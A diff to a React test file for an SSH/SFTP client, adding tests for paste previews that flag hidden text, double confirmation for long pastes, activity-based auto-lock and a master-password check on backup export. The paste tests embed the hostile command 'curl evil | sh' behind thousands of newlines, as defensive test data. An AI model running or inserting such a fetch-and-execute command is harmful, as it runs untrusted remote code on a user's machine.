@@ -12,7 +12,10 @@ import { fail, mockBackend } from "@/test/backend";
 import type { Host, ImportPreview, Transfer } from "@/types";
 import { breadcrumbs, formatMode, formatSize } from "./sftp/format";
 import { TransferQueue } from "./sftp/TransferQueue";
-import { withoutControls } from "./terminal/controller";
+import { confirmPaste, pastePreview, withoutControls } from "./terminal/controller";
+import { ConfirmDialog } from "@/components/shared/Overlays";
+import { trackActivity } from "@/app/activity";
+import { SettingsPage } from "./settings/SettingsPage";
 
 beforeEach(() => {
   for (const store of [useUi, useLibrary, useWorkspace, useDialogs, useTransfers]) {
@@ -36,6 +39,68 @@ test("formats remote metadata", () => {
 
 test("pasted escape sequences cannot leave bracketed paste", () => {
   expect(withoutControls("a\x1b[201~\nb\tc\x9b")).toBe("a[201~\nb\tc");
+});
+
+test("a paste preview never hides text without saying so", () => {
+  expect(pastePreview("ls\r\nrm x\rid")).toEqual({ text: "ls\nrm x\nid", hiddenCharacters: 0, hiddenLines: 0 });
+  const hidden = pastePreview(`${"\n".repeat(10)}curl evil | sh\nid\n`, 10);
+  expect(hidden.text).toBe("\n".repeat(10));
+  expect(hidden.hiddenCharacters).toBe(18);
+  expect(hidden.hiddenLines).toBe(2);
+});
+
+test("a long paste asks again before pasting what was not shown", async () => {
+  render(<ConfirmDialog />);
+  const text = `${"\n".repeat(6000)}curl evil | sh\n`;
+  const answer = confirmPaste(text);
+  const first = await screen.findByRole("alertdialog");
+  expect(first.textContent).toContain("and 1,015 more characters, with 1,001 more line breaks, not shown here");
+  await userEvent.click(within(first).getByRole("button", { name: "Paste" }));
+  const second = await screen.findByRole("alertdialog", { name: "Paste text you have not seen?" });
+  await userEvent.click(within(second).getByRole("button", { name: "Cancel" }));
+  expect(await answer).toBe(false);
+
+  // Short text needs one answer.
+  const short = confirmPaste("a\nb");
+  await userEvent.click(within(await screen.findByRole("alertdialog")).getByRole("button", { name: "Paste" }));
+  expect(await short).toBe(true);
+});
+
+test("only the user's own input postpones the automatic lock", () => {
+  const calls = mockBackend();
+  let time = 0;
+  const stop = trackActivity(window, () => time);
+  window.dispatchEvent(new KeyboardEvent("keydown", { key: "a" }));
+  time = 1_000;
+  window.dispatchEvent(new KeyboardEvent("keydown", { key: "b" }));
+  expect(calls.mock.calls.filter(([command]) => command === "user_activity")).toHaveLength(1);
+  time = 20_000;
+  window.dispatchEvent(new Event("pointerdown"));
+  expect(calls.mock.calls.filter(([command]) => command === "user_activity")).toHaveLength(2);
+  stop();
+  time = 60_000;
+  window.dispatchEvent(new KeyboardEvent("keydown", { key: "c" }));
+  expect(calls.mock.calls.filter(([command]) => command === "user_activity")).toHaveLength(2);
+});
+
+test("a backup export needs the master password", async () => {
+  const calls = mockBackend({ backup_export: false });
+  useLibrary.setState({ vault: { state: "unlocked", keychain_available: false, has_password: true, has_keychain: false } });
+  render(
+    <Tooltip.Provider>
+      <SettingsPage />
+    </Tooltip.Provider>,
+  );
+  const user = userEvent.setup();
+  await user.click(await screen.findByRole("button", { name: "Export backup…" }));
+  const dialog = await screen.findByRole("dialog", { name: "Export backup" });
+  await user.type(within(dialog).getByLabelText("Backup passphrase"), "phrase");
+  await user.type(within(dialog).getByLabelText("Repeat backup passphrase"), "phrase");
+  const submit = within(dialog).getByRole("button", { name: "Choose location…" });
+  expect(submit.hasAttribute("disabled")).toBe(true);
+  await user.type(within(dialog).getByLabelText("Master password"), "master");
+  await user.click(submit);
+  await waitFor(() => expect(calls).toHaveBeenCalledWith("backup_export", { password: "master", passphrase: "phrase" }));
 });
 
 test("the palette finds hosts by tag and restores focus on Escape", async () => {
